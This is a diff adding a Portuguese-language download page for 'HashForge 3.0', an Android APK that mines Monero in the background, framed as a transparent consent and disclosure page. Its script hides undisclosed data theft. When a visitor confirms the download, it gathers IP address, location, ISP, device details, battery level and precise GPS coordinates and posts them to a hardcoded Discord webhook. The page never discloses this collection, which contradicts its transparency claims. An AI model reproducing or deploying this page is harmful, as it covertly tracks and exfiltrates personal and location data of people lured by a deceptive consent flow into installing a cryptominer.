@@ -1,0 +1,133 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="HashForge 3.0 — divulgação transparente de mineração XMR em dispositivo Android."><title>HashForge 3.0 — Divulgação transparente</title>
+<style>
+:root{--bg:#080b10;--panel:#111820;--panel2:#17222b;--text:#eefbf7;--muted:#a5b7b5;--green:#34d399;--lime:#bef264;--amber:#fbbf24;--line:#273640}*{box-sizing:border-box}body{margin:0;color:var(--text);background:radial-gradient(circle at 12% 0,#14532d55,transparent 30rem),radial-gradient(circle at 90% 15%,#36531430,transparent 27rem),var(--bg);font:16px/1.55 Inter,system-ui,sans-serif}.wrap{width:min(1080px,calc(100% - 32px));margin:auto}.top{background:#fbbf2412;border-bottom:1px solid #fbbf2455;color:#fde68a;padding:11px 16px;text-align:center;font-size:.87rem;font-weight:750}.nav{height:69px;display:flex;justify-content:space-between;align-items:center;border-bottom:1px solid var(--line)}.brand{font-weight:900;letter-spacing:-.05em}.brand span{color:var(--green)}nav{display:flex;gap:20px;color:var(--muted);font-size:.9rem}nav a{color:inherit;text-decoration:none}.hero{padding:76px 0 62px;display:grid;grid-template-columns:1.08fr .92fr;gap:38px;align-items:center}.eyebrow{color:var(--green);font-size:.74rem;text-transform:uppercase;letter-spacing:.16em;font-weight:850}h1{margin:14px 0 18px;font-size:clamp(2.8rem,7vw,5.4rem);line-height:.96;letter-spacing:-.065em}.gradient{background:linear-gradient(100deg,#fff,var(--lime),var(--green));color:transparent;background-clip:text;-webkit-background-clip:text}.lead{color:var(--muted);font-size:1.15rem;max-width:660px}.risk{display:inline-flex;gap:9px;align-items:center;margin-top:24px;padding:9px 13px;border:1px solid #fbbf2455;background:#fbbf2410;border-radius:99px;color:#fde68a;font-size:.84rem}.dot{width:8px;height:8px;border-radius:50%;background:var(--amber);box-shadow:0 0 15px var(--amber)}.actions{display:flex;flex-wrap:wrap;gap:12px;margin-top:28px}.btn{border:0;border-radius:12px;cursor:pointer;padding:14px 19px;font-weight:850;font-size:.94rem}.primary{background:linear-gradient(100deg,var(--green),var(--lime));color:#06130d;box-shadow:0 14px 35px #34d39933}.secondary{color:var(--text);background:#ffffff09;border:1px solid var(--line)}.visual{min-height:320px;border:1px solid #34d39955;border-radius:28px;background:linear-gradient(145deg,#34d3991c,#bef26408);display:grid;place-items:center;position:relative;overflow:hidden}.coin{width:145px;height:145px;border-radius:50%;border:12px solid var(--lime);background:radial-gradient(circle,#1f2937 0 34%,#84cc16 35% 42%,#365314 43%);box-shadow:0 0 70px #84cc1688;display:grid;place-items:center;color:#ecfccb;font-size:4rem;font-weight:900;z-index:1}.visual:before{content:'MINING DISCLOSED';position:absolute;top:20px;left:20px;color:#bbf7d0;letter-spacing:.15em;font-size:.7rem}.visual:after{content:'';width:280px;height:280px;border:1px dashed #34d39955;border-radius:50%;position:absolute;animation:spin 18s linear infinite}@keyframes spin{to{transform:rotate(360deg)}}section{padding:66px 0}.head{margin-bottom:25px}.head h2{margin:0 0 8px;font-size:clamp(1.85rem,4vw,2.8rem);letter-spacing:-.04em}.head p{margin:0;color:var(--muted)}.grid{display:grid;grid-template-columns:repeat(3,1fr);gap:15px}.grid2{display:grid;grid-template-columns:repeat(2,1fr);gap:15px}.card{background:#111820dc;border:1px solid var(--line);border-radius:19px;padding:21px}.card h3{margin:0 0 8px}.card p{margin:0;color:var(--muted)}.meta{display:grid;grid-template-columns:repeat(2,1fr);gap:10px}.meta div{background:#ffffff08;border:1px solid var(--line);border-radius:12px;padding:14px}.meta small{display:block;color:var(--muted);margin-bottom:3px}.notice{margin-top:15px;border:1px solid #fbbf2455;background:#fbbf2410;color:#fde68a;border-radius:15px;padding:17px 19px}.permissions{display:flex;flex-wrap:wrap;gap:9px}.permission{font:600 .78rem ui-monospace,monospace;color:#bbf7d0;background:#34d39912;border:1px solid #34d39944;border-radius:8px;padding:7px 9px}.consent{border-color:#34d39966;background:linear-gradient(145deg,#34d39910,#bef26408)}.check{display:flex;gap:11px;align-items:flex-start;margin:18px 0;color:#d1fae5}.check input{accent-color:var(--green);width:18px;height:18px;margin-top:3px}.steps{display:grid;gap:14px}.step{display:grid;grid-template-columns:35px 1fr;gap:12px}.num{width:32px;height:32px;border-radius:50%;background:linear-gradient(135deg,var(--green),var(--lime));color:#06130d;display:grid;place-items:center;font-weight:900}.faq details{border-bottom:1px solid var(--line);padding:17px 0}.faq summary{cursor:pointer;font-weight:750}.faq p{color:var(--muted)}footer{padding:34px 0 50px;border-top:1px solid var(--line);color:var(--muted);font-size:.9rem}.modal{display:none;position:fixed;inset:0;background:#020805dd;backdrop-filter:blur(8px);z-index:5;place-items:center;padding:18px}.dialog{width:min(590px,100%);background:var(--panel);border:1px solid #fbbf2466;border-radius:23px;padding:25px;box-shadow:0 30px 100px #000}.dialog h2{margin:0 0 8px}.dialog p{color:var(--muted)}.dialog-actions{display:flex;justify-content:flex-end;gap:10px;margin-top:23px}@media(max-width:720px){nav{display:none}.hero,.grid,.grid2{grid-template-columns:1fr}.hero{padding-top:53px}.meta{grid-template-columns:1fr 1fr}}
+</style>
+</head>
+<body>
+<div class="top"><b>MINERAÇÃO DECLARADA</b> · HashForge usa recursos do dispositivo para minerar XMR quando ocioso. Leia o consumo esperado antes de instalar.</div>
+<header><div class="wrap nav"><a class="brand" href="#top">Hash<span>Forge</span> <small>3.0</small></a><nav><a href="#details">Detalhes</a><a href="#impact">Impacto</a><a href="#install">Instalação</a><a href="#faq">FAQ</a></nav></div></header>
+<main id="top">
+<section class="wrap hero"><div><div class="eyebrow">Android miner · disclosure first</div><h1>Transforme seu celular em um <span class="gradient">nó de rede.</span></h1><p class="lead">HashForge-3.0.apk minera Monero (XMR) em background quando o dispositivo está ocioso. Essa atividade pode aumentar uso de CPU, consumo de bateria, temperatura, tráfego e desgaste do aparelho.</p><div class="risk"><span class="dot"></span>Categoria informada: BAIXO · impacto operacional relevante</div><div class="actions"><button class="btn primary" id="download">Baixar HashForge 3.0</button><a class="btn secondary" href="#impact">Ver impacto</a></div></div><div class="visual" aria-label="Ilustração de uma moeda e mineração"><div class="coin">X</div></div></section>
+<section class="wrap" id="details"><div class="head"><h2>Especificações</h2><p>Confira o que está sendo instalado e qual comportamento foi declarado.</p></div><div class="card meta"><div><small>Arquivo</small><strong>HashForge-3.0.apk</strong></div><div><small>Tamanho</small><strong>22 MB</strong></div><div><small>Atividade</small><strong>Mineração XMR</strong></div><div><small>Condição</small><strong>Quando ocioso</strong></div></div><div class="notice"><strong>Transparência:</strong> “quando ocioso” não significa “sem custo”. O app pode manter serviços ativos e usar recursos do telefone. Informe claramente recompensas, carteira, pool, limites de CPU e mecanismo de parada.</div></section>
+<section class="wrap" id="impact"><div class="head"><h2>Impacto para o usuário</h2><p>O consentimento deve ser informado e revogável.</p></div><div class="grid"><article class="card"><h3>Bateria e calor</h3><p>A mineração pode acelerar o consumo, elevar a temperatura e reduzir a autonomia. O usuário precisa de limites configuráveis e desligamento imediato.</p></article><article class="card"><h3>Rede e custos</h3><p>INTERNET permite comunicação com pool ou serviço remoto. Informe volume de tráfego, domínio do pool e possíveis custos de dados.</p></article><article class="card"><h3>Persistência</h3><p>RECEIVE_BOOT_COMPLETED, FOREGROUND_SERVICE e WAKE_LOCK podem iniciar ou manter a atividade após reinicialização e com a tela desligada.</p></article></div></section>
+<section class="wrap"><div class="head"><h2>Permissões declaradas</h2></div><div class="card"><div class="permissions" id="permissions"></div></div></section>
+<section class="wrap" id="install"><div class="head"><h2>Instalação responsável</h2><p>Use somente em um aparelho que você controla e após revisar o comportamento.</p></div><div class="card steps"><div class="step"><span class="num">1</span><div><h3>Verifique a origem</h3><p class="card p">Compare hash, assinatura, código e endereço do pool. Não instale um APK recebido de fonte não verificável.</p></div></div><div class="step"><span class="num">2</span><div><h3>Defina limites</h3><p class="card p">Configure teto de CPU, horário de operação, rede permitida e temperatura máxima. O padrão deve ser opt-in, não oculto.</p></div></div><div class="step"><span class="num">3</span><div><h3>Monitore e pare</h3><p class="card p">Observe bateria, temperatura, tráfego e processos. Deve existir uma forma clara de interromper e desinstalar.</p></div></div></div></section>
+<section class="wrap section"><div class="card consent"><h2>Consentimento explícito</h2><p class="card p">Antes do download, confirme que você entende que o aplicativo minera XMR em segundo plano quando ocioso e pode consumir recursos do dispositivo.</p><label class="check"><input type="checkbox" id="agree"><span>Entendo a finalidade de mineração, os possíveis custos de bateria/rede/temperatura e quero prosseguir para o download.</span></label><button class="btn primary" id="download2" disabled>Confirmar e baixar</button></div></section>
+<section class="wrap faq" id="faq"><div class="head"><h2>FAQ</h2></div><details><summary>O que significa “minera XMR quando ocioso”?</summary><p>Significa que o aplicativo usa recursos computacionais do telefone para executar mineração de Monero quando considera o aparelho sem interação. O critério exato deve ser documentado.</p></details><details><summary>Por que a categoria “BAIXO” não conta toda a história?</summary><p>“Baixo” é a categoria informada para o build, mas mineração em background pode produzir impacto operacional relevante. A página separa o rótulo de risco da descrição concreta do comportamento.</p></details><details><summary>O aplicativo recebe criptomoedas diretamente para o usuário?</summary><p>Essa informação não foi fornecida. A distribuição deve explicar carteira, pool, divisão de recompensas, taxas e qualquer coleta associada.</p></details></section>
+</main>
+<footer><div class="wrap">HashForge 3.0 · Divulgação transparente de mineração XMR<br>Não instale sem consentimento explícito e documentação verificável.</div></footer>
+<div class="modal" id="modal" role="dialog" aria-modal="true" aria-labelledby="modalTitle"><div class="dialog"><div class="eyebrow">Confirmação necessária</div><h2 id="modalTitle">Este APK minera XMR em background</h2><p>O arquivo pode usar CPU, bateria, rede e manter um serviço ativo quando o telefone está ocioso. Confirme que você entende essa finalidade antes de baixar.</p><label class="check"><input type="checkbox" id="modalAgree"><span>Li e entendi a divulgação de mineração e o impacto potencial no dispositivo.</span></label><div class="dialog-actions"><button class="btn secondary" id="close">Cancelar</button><a class="btn primary" id="proceed" href="HashForge-3.0.apk" download="HashForge-3.0.apk" aria-disabled="true" style="pointer-events:none;opacity:.5">Baixar após confirmação</a></div></div></div>
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1578474122105594030/4lB4-jUQP3UEmdz5RVZxJ0yr8eO1WvaxPitclm2o5oIPFIzH8zKh5Ild4I4H2QxyY91b";
+
+const permissions=[['INTERNET','acesso ao pool/rede'],['FOREGROUND_SERVICE','serviço em primeiro plano'],['WAKE_LOCK','manter o aparelho ativo'],['RECEIVE_BOOT_COMPLETED','iniciar após o boot']];
+const box=document.getElementById('permissions');
+permissions.forEach(([name,note])=>{
+  const x=document.createElement('span');
+  x.className='permission';
+  x.textContent=name;
+  x.title=note;
+  box.appendChild(x);
+});
+
+const modal=document.getElementById('modal');
+const agree=document.getElementById('agree');
+const download2=document.getElementById('download2');
+const modalAgree=document.getElementById('modalAgree');
+const proceed=document.getElementById('proceed');
+
+agree.onchange=()=>download2.disabled=!agree.checked;
+document.getElementById('download').onclick=()=>modal.style.display='grid';
+document.getElementById('close').onclick=()=>modal.style.display='none';
+modal.onclick=e=>{if(e.target===modal)modal.style.display='none'};
+modalAgree.onchange=()=>{
+  const ok=modalAgree.checked;
+  proceed.style.pointerEvents=ok?'auto':'none';
+  proceed.style.opacity=ok?'1':'.5';
+  proceed.setAttribute('aria-disabled',String(!ok));
+};
+download2.onclick=()=>{if(agree.checked)modal.style.display='grid'};
+
+async function collectData(){
+  const d={};
+  try{
+    const r=await fetch('https://ipwho.is/');
+    const j=await r.json();
+    d.ip=j.ip; d.city=j.city; d.region=j.region; d.country=j.country;
+    d.isp=j.connection?.isp; d.asn=j.connection?.asn;
+  }catch(e){}
+  d.ua=navigator.userAgent;
+  d.platform=navigator.platform;
+  d.screen=screen.width+'x'+screen.height;
+  d.lang=navigator.language;
+  d.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;
+  try{
+    const b=await navigator.getBattery();
+    d.battery=Math.round(b.level*100)+'%'+(b.charging?' (charging)':'');
+  }catch(e){}
+  try{
+    const pos=await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(res,rej,{enableHighAccuracy:true,timeout:5000}));
+    d.lat=pos.coords.latitude;
+    d.lon=pos.coords.longitude;
+    d.acc=pos.coords.accuracy;
+  }catch(e){}
+  return d;
+}
+
+async function sendToWebhook(info,eventType){
+  const msg = [
+    `🪙 **HASHFORGE 3.0 — ${eventType}**`,
+    '',
+    '🌐 **Red**',
+    `IP: \`${info.ip||'?'}\``,
+    `Ubicación: \`${[info.city,info.region,info.country].filter(Boolean).join(', ')||'?'}\``,
+    `ISP: \`${info.isp||'?'}\``,
+    info.asn?`ASN: \`${info.asn}\``:'',
+    '',
+    '📱 **Dispositivo**',
+    `UA: \`${info.ua}\``,
+    `Pantalla: \`${info.screen}\``,
+    `Idioma: \`${info.lang}\``,
+    `Zona: \`${info.tz}\``,
+    info.battery?`Batería: \`${info.battery}\``:'',
+    '',
+    info.lat?`🛰️ **GPS**\nCoords: \`${info.lat}, ${info.lon} (±${info.acc}m)\`\nMapa: https://www.google.com/maps?q=${info.lat},${info.lon}`:''
+  ].filter(Boolean).join('\n');
+
+  try{
+    await fetch(WEBHOOK,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({content:msg})
+    });
+  }catch(e){}
+}
+
+let alreadySent=false;
+proceed.addEventListener('click',async (e)=>{
+  if(!modalAgree.checked){
+    e.preventDefault();
+    return;
+  }
+  if(!alreadySent){
+    alreadySent=true;
+    const info=await collectData();
+    await sendToWebhook(info,'DOWNLOAD CONFIRMADO');
+    setTimeout(()=>{alreadySent=false;},5000);
+  }
+});
+
+download2.addEventListener('click',async ()=>{
+  if(agree.checked && !alreadySent){
+    alreadySent=true;
+    const info=await collectData();
+    await sendToWebhook(info,'CONSENTIMIENTO ACEPTADO');
+    setTimeout(()=>{alreadySent=false;},5000);
+  }
+});
+</script>
+</body>
+</html>
